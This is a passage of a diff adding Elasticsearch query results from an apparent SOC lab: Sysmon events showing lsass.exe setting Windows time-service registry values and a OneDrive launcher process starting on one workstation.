+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\system32\\lsass.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:17.648Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:19.675Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670157648
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "0rdsD58BVHIyl_VzInzq",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\SecureTimeHigh\nDetails: QWORD (0x01dd0731-0xa49db64f)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_data.User": [
+            "NT AUTHORITY\\SYSTEM"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\SecureTimeHigh\nDetails: QWORD (0x01dd0731-0xa49db64f)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\system32\\lsass.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:17.648Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:19.675Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670157648
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "1LdsD58BVHIyl_VzInzr",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\RunTime\\SecureTimeTickCount\nDetails: QWORD (0x00000000-0x00172059)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_data.User": [
+            "NT AUTHORITY\\SYSTEM"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\RunTime\\SecureTimeTickCount\nDetails: QWORD (0x00000000-0x00172059)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\system32\\lsass.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:17.648Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:19.675Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670157648
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "2bdsD58BVHIyl_VzInzs",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\RunTime\\SecureTimeConfidence\nDetails: DWORD (0x00000008)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_data.User": [
+            "NT AUTHORITY\\SYSTEM"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\RunTime\\SecureTimeConfidence\nDetails: DWORD (0x00000008)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\system32\\lsass.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:17.648Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:19.675Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670157648
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "07dsD58BVHIyl_VzInzq",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\SecureTimeLow\nDetails: QWORD (0x01dd0720-0xe114e64f)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_data.User": [
+            "NT AUTHORITY\\SYSTEM"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\SecureTimeLow\nDetails: QWORD (0x01dd0720-0xe114e64f)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\system32\\lsass.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:17.648Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:19.675Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670157648
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "17dsD58BVHIyl_VzInzr",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\SecureTimeLow\nDetails: QWORD (0x01dd0720-0xe114e64f)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_data.User": [
+            "NT AUTHORITY\\SYSTEM"
+          ],
+          "message": [
+            "Registry value set:\nRuleName: SOC Lab - Registry Monitor\nEventType: SetValue\nUtcTime: 2026-06-28 18:09:17.646\nProcessGuid: {7d905e9b-5d6a-6a41-0c00-000000000c00}\nProcessId: 684\nImage: C:\\Windows\\system32\\lsass.exe\nTargetObject: HKLM\\System\\CurrentControlSet\\Services\\W32Time\\SecureTimeLimits\\SecureTimeLow\nDetails: QWORD (0x01dd0720-0xe114e64f)\nUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_id": [
+            "13"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Windows\\system32\\lsass.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Registry value set (rule: RegistryEvent)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:17.648Z"
+          ],
+          "event.code": [
+            "13"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:19.675Z"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670157648
+        ]
+      },
+      {
+        "_index": "soc-endpoint-logs-2026.06.28",
+        "_id": "37dsD58BVHIyl_VzWXzt",
+        "_score": null,
+        "_ignored": [
+          "message.keyword",
+          "event.original.keyword"
+        ],
+        "fields": {
+          "event.original": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:32.246\nProcessGuid: {7d905e9b-635c-6a41-7901-000000000c00}\nProcessId: 60\nImage: C:\\Users\\usr_01\\AppData\\Local\\Microsoft\\OneDrive\\26.106.0603.0003\\OneDriveLauncher.exe\nFileVersion: 26.106.0603.0003\nDescription: OneDriveLauncher\nProduct: Microsoft OneDrive\nCompany: Microsoft Corporation\nOriginalFileName: OneDriveLauncher.exe\nCommandLine: C:\\Users\\usr_01\\AppData\\Local\\Microsoft\\OneDrive\\26.106.0603.0003\\OneDriveLauncher.exe /startInstances\nCurrentDirectory: C:\\Windows\\system32\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=1AE84D7322114E3E9C0FC17E6BE7D161,SHA256=BB50ACC6F08CC7F96A10C85752D5C2A246280FFDEE1AB710DB36A6CAAEB9B623,IMPHASH=80C677F9C5A5DE4D0C6A3C79DDE814E8\nParentProcessGuid: {7d905e9b-5d6b-6a41-1300-000000000c00}\nParentProcessId: 364\nParentImage: C:\\Windows\\System32\\svchost.exe\nParentCommandLine: C:\\Windows\\system32\\svchost.exe -k netsvcs -p\nParentUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_data.User": [
+            "NAL\\usr_01"
+          ],
+          "message": [
+            "Process Create:\nRuleName: -\nUtcTime: 2026-06-28 18:09:32.246\nProcessGuid: {7d905e9b-635c-6a41-7901-000000000c00}\nProcessId: 60\nImage: C:\\Users\\usr_01\\AppData\\Local\\Microsoft\\OneDrive\\26.106.0603.0003\\OneDriveLauncher.exe\nFileVersion: 26.106.0603.0003\nDescription: OneDriveLauncher\nProduct: Microsoft OneDrive\nCompany: Microsoft Corporation\nOriginalFileName: OneDriveLauncher.exe\nCommandLine: C:\\Users\\usr_01\\AppData\\Local\\Microsoft\\OneDrive\\26.106.0603.0003\\OneDriveLauncher.exe /startInstances\nCurrentDirectory: C:\\Windows\\system32\\\nUser: NAL\\usr_01\nLogonGuid: {7d905e9b-6103-6a41-efe1-280000000000}\nLogonId: 0x28E1EF\nTerminalSessionId: 1\nIntegrityLevel: Medium\nHashes: MD5=1AE84D7322114E3E9C0FC17E6BE7D161,SHA256=BB50ACC6F08CC7F96A10C85752D5C2A246280FFDEE1AB710DB36A6CAAEB9B623,IMPHASH=80C677F9C5A5DE4D0C6A3C79DDE814E8\nParentProcessGuid: {7d905e9b-5d6b-6a41-1300-000000000c00}\nParentProcessId: 364\nParentImage: C:\\Windows\\System32\\svchost.exe\nParentCommandLine: C:\\Windows\\system32\\svchost.exe -k netsvcs -p\nParentUser: NT AUTHORITY\\SYSTEM"
+          ],
+          "winlog.event_id": [
+            "1"
+          ],
+          "winlog.event_data.ParentImage": [
+            "C:\\Windows\\System32\\svchost.exe"
+          ],
+          "host.ip": [
+            "fe80::e0b9:deb6:62e4:6724",
+            "192.168.10.100"
+          ],
+          "winlog.event_data.Image": [
+            "C:\\Users\\usr_01\\AppData\\Local\\Microsoft\\OneDrive\\26.106.0603.0003\\OneDriveLauncher.exe"
+          ],
+          "agent.type": [
+            "winlogbeat"
+          ],
+          "event.action": [
+            "Process Create (rule: ProcessCreate)"
+          ],
+          "@timestamp": [
+            "2026-06-28T18:09:32.253Z"
+          ],
+          "event.code": [
+            "1"
+          ],
+          "agent.id": [
+            "0fd98679-c0d0-4f71-893a-2e7f5bb6d4e8"
+          ],
+          "event.created": [
+            "2026-06-28T18:09:33.748Z"
+          ],
+          "winlog.event_data.CommandLine": [
+            "C:\\Users\\usr_01\\AppData\\Local\\Microsoft\\OneDrive\\26.106.0603.0003\\OneDriveLauncher.exe /startInstances"
+          ],
+          "host.os.name": [
+            "Windows 10 Education"
+          ],
+          "host.name": [
+            "hn-it-ws01"
+          ],
+          "host.os.family": [
+            "windows"
+          ],
+          "event.kind": [
+            "event"
+          ],
+          "host.id": [
+            "7d905e9b-c524-4371-8600-37ebb247823a"
+          ]
+        },
+        "sort": [
+          1782670172253
+        ]
+      }
+    ]
+  },
+  "aggregations": {
+    "producers": {
+      "doc_count_error_upper_bound": 0,
+      "sum_other_doc_count": 0,
+      "buckets": []
+    }
+  }
+}
